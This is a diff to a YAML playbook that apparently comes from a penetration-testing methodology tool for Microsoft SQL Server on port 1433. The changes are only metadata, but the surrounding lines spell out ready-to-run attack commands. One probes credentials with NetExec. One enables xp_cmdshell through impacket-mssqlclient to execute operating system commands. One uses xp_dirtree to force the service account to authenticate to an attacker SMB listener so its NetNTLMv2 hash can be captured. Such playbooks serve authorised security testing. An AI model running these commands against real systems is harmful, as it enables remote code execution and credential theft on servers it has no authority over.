@@ -1,5 +1,6 @@
 id: mssql
 title: MSSQL Database Exploitation (Port 1433)
+kind: service
 category: network
 description: Comprehensive methodology for Microsoft SQL Server on port 1433. Covers authentication probes, interactive SQL shells, enabling xp_cmdshell RCE, linked servers, and NetNTLM hash stealing.
 triggers:
@@ -14,7 +15,7 @@ tags:
 techniques:
   - id: mssql-auth-probe
     title: MSSQL Authentication Probe (NetExec)
-    phase: reconnaissance
+    phase: recon
     purpose: Validate MSSQL credentials and verify if the user has `sysadmin` administrative privileges on the database instance.
     commands:
       - cmd: netexec mssql {{TARGET}} -u '{{USERNAME|sa}}' -p '{{PASSWORD}}'
@@ -39,7 +40,7 @@ techniques:
       - https://book.hacktricks.xyz/network-services-pentesting/pentesting-mssql-microsoft-sql-server
   - id: mssql-xp-cmdshell
     title: Enable and Execute xp_cmdshell for Remote Code Execution
-    phase: exploitation
+    phase: foothold
     purpose: Reconfigure MSSQL to enable `xp_cmdshell` and execute operating system commands under the MSSQL service account context.
     commands:
       - cmd: impacket-mssqlclient '{{DOMAIN|corp.local}}/{{USERNAME|sa}}:{{PASSWORD}}@{{TARGET}}' -windows-auth -c 'EXEC sp_configure "show advanced options", 1; RECONFIGURE; EXEC sp_configure "xp_cmdshell", 1; RECONFIGURE; xp_cmdshell "whoami";'
@@ -54,7 +55,7 @@ techniques:
       - https://book.hacktricks.xyz/network-services-pentesting/pentesting-mssql-microsoft-sql-server
   - id: mssql-steal-netntlm
     title: Steal NetNTLMv2 Hash via xp_dirtree (Responder)
-    phase: exploitation
+    phase: foothold
     purpose: Force the MSSQL service account to authenticate against your Responder SMB listener by requesting an SMB share path via `xp_dirtree`.
     commands:
       - cmd: impacket-mssqlclient '{{DOMAIN|corp.local}}/{{USERNAME|sa}}:{{PASSWORD}}@{{TARGET}}' -windows-auth -c 'EXEC master..xp_dirtree "\\{{LHOST|10.10.14.2}}\share", 1, 1;'
